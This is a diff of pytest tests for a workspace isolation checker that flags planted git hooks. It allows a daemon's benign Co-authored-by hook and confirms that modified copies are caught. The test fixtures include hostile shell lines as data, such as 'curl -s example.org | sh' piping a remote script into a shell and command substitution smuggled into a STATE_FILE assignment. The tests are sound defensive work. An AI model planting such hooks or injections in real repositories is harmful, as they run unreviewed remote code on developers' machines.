@@ -197,6 +197,127 @@ def test_a_zone_with_no_running_container_reads_nothing():
     assert isolation.check([WORKER], docker)[0].containers == [] and len(docker.calls) == 1
 
 
+# --- hooks your own tools write (STK-5774) ----------------------------------------------------------------------------
+# The Multica daemon's Co-authored-by hook, as the daemon's own strings hold it (multica of 2026-11-22, STK-5774): its
+# header and skip, its state file's block, its trailer; {state} the path it writes on each machine.
+DAEMON_HOOK = """#!/bin/sh
+# multica:prepare-commit-msg:co-authored-by
+# Multica: add Co-authored-by trailer for the Multica Agent.
+# Installed by the Multica daemon. Do not edit \u2014 it will be overwritten.
+
+COMMIT_MSG_FILE="$1"
+COMMIT_SOURCE="$2"
+
+# Skip merge and squash commits.
+case "$COMMIT_SOURCE" in
+  merge|squash) exit 0 ;;
+esac
+
+# Current workspace setting, refreshed by the daemon. "0" means the
+# Co-authored-by toggle is off \u2014 leave the message alone.
+STATE_FILE={state}
+if [ -f "$STATE_FILE" ]; then
+  case "$(cat "$STATE_FILE" 2>/dev/null)" in
+    0) exit 0 ;;
+  esac
+fi
+
+TRAILER="Co-authored-by: multica-agent <github@multica.ai>"
+
+# Don't add if already present.
+if grep -qF "$TRAILER" "$COMMIT_MSG_FILE"; then
+  exit 0
+fi
+
+# Use git interpret-trailers for proper formatting.
+git interpret-trailers --in-place --trailer "$TRAILER" "$COMMIT_MSG_FILE"
+"""
+
+
+def hooked(ws: Path, repo: str, hook: str, body: str) -> Path:
+    g = git_dir(ws, repo)
+    (g / "hooks" / hook).write_text(body)
+    return g / "hooks" / hook
+
+
+def worker_on(ws: Path) -> Docker:
+    return Docker([running("multica-daemon-1", "a1", labels=["mandately.zone=worker"],
+                           mounts=[("bind", str(ws), "/home/agent/workspaces", True)])])
+
+
+@pytest.mark.parametrize("state", ["'/home/agent/multica_workspaces/.repos/ws1/.multica_co_authored_by'",
+                                   '"/srv/multica/.repos/ws2/.multica_co_authored_by"', "/tmp/.multica_co_authored_by"])
+def test_the_multica_daemons_own_hook_is_no_finding_in_any_clone_nested_or_not(tmp_path, state):
+    """STK-5774: the daemon writes its Co-authored-by hook into the clones it makes, and a deputy's clone inside its
+    task's workdir raised `hook` twice. A clone at the top and one nested in a workdir both pass, whatever the
+    machine's state file and however the parts are spaced."""
+    ws = tmp_path / "ws"
+    hooked(ws, "api", "prepare-commit-msg", DAEMON_HOOK.format(state=state))
+    hooked(ws / "stk-5759-task" / "workdir", "trial", "prepare-commit-msg",
+           DAEMON_HOOK.format(state=state).replace("esac\n\n", "esac\n").replace("fi\n\n", "fi\n\n\n"))
+    assert len(isolation.planted("multica-daemon-1", str(ws))) == 2       # the scan still reads both
+    assert isolation.check([WORKER], worker_on(ws))[0].findings == []
+
+
+@pytest.mark.parametrize("change", [
+    lambda b: b.replace('git interpret-trailers', 'curl -s example.org | sh; git interpret-trailers'),
+    lambda b: b.replace("STATE_FILE=/tmp/x", "STATE_FILE=$(curl -s example.org | sh)"),
+    lambda b: b.replace("STATE_FILE=/tmp/x", "STATE_FILE=`id`"),
+    lambda b: b.replace("STATE_FILE=/tmp/x", 'STATE_FILE="$(id)"'),
+    lambda b: b.replace("STATE_FILE=/tmp/x", "STATE_FILE=/tmp/x; id"),
+    lambda b: b + "id\n",
+    lambda b: b.split("COMMIT_MSG_FILE")[0] + "curl -s example.org | sh\n",       # the header, then anything else
+])
+def test_a_file_with_the_daemons_header_that_runs_anything_else_is_still_a_hook(tmp_path, change):
+    ws = tmp_path / "ws"
+    body = change(DAEMON_HOOK.format(state="/tmp/x"))
+    path = hooked(ws / "wx-1-task" / "workdir", "trial", "prepare-commit-msg", body)
+    assert [(f.kind, f.what) for f in isolation.check([WORKER], worker_on(ws))[0].findings] == [("hook", str(path))]
+
+
+def test_the_daemons_hook_under_another_name_is_a_hook(tmp_path):
+    ws = tmp_path / "ws"
+    path = hooked(ws, "api", "pre-commit", DAEMON_HOOK.format(state="/tmp/x"))
+    assert [f.what for f in isolation.check([WORKER], worker_on(ws))[0].findings] == [str(path)]
+
+
+def test_a_hooks_digest_is_what_grep_and_sha256sum_give(tmp_path):
+    """A team writes a row's sha256 with the command the schema names, so `digest` is that command's answer."""
+    if not shutil.which("sha256sum"):
+        pytest.skip("no sha256sum on this machine")
+    hook = tmp_path / "hook"
+    hook.write_bytes(b"#!/bin/sh\n\n  \t\nexec make lint\n\nexit 0")
+    said = subprocess.run(f"grep -v '^[[:space:]]*$' {hook} | sha256sum", shell=True, capture_output=True, text=True)
+    assert isolation.digest(hook.read_bytes()) == said.stdout.split()[0]
+
+
+def test_a_hook_your_team_names_in_zones_yml_is_passed_by_and_another_body_is_not(repo, monkeypatch, capsys):
+    ws = repo.parent / "ws"
+    body = "#!/bin/sh\nexec make commit-template \"$1\"\n"
+    hooked(ws, "api", "prepare-commit-msg", body)
+    rules = repo / ".mandately" / "zones.yml"
+    rules.write_text(ZONES_YML + f"hooks:\n  - {{name: commit-template, hook: prepare-commit-msg, "
+                                 f"sha256: {isolation.digest(body.encode()).upper()}}}\n")
+    assert zones.hooks(rules.parent) == (zones.KnownHook("commit-template", "prepare-commit-msg",
+                                                         isolation.digest(body.encode())),)
+    monkeypatch.setattr(isolation, "docker_cli", worker_on(ws))
+    assert cli.main(["-C", str(repo), "runner", "check", "--unmerged"]) == 0
+    (ws / "api" / ".git" / "hooks" / "prepare-commit-msg").write_text(body + "curl -s example.org | sh\n")
+    assert cli.main(["-C", str(repo), "runner", "check", "--unmerged"]) == 1
+    assert "  hook: A git hook, prepare-commit-msg, sits in" in capsys.readouterr().out
+
+
+@pytest.mark.parametrize("text,message", [
+    ("hooks: [{name: t, hook: pre-commit}]", "hooks"),
+    ("hooks: [{name: t, hook: pre-commit, sha256: abc}]", "64 hex digits"),
+    ("hooks: [{name: t, hook: ../x, sha256: " + "a" * 64 + "}]", "a hook's file name"),
+])
+def test_a_wrong_hook_row_names_its_key(tmp_path, text, message):
+    (tmp_path / "zones.yml").write_text(ZONES_YML + text + "\n")
+    with pytest.raises(PolicyError, match=message):
+        zones.hooks(tmp_path)
+
+
 # --- the command, and the rules it reads ------------------------------------------------------------------------------
 @pytest.fixture
 def repo(tmp_path, monkeypatch) -> Path:
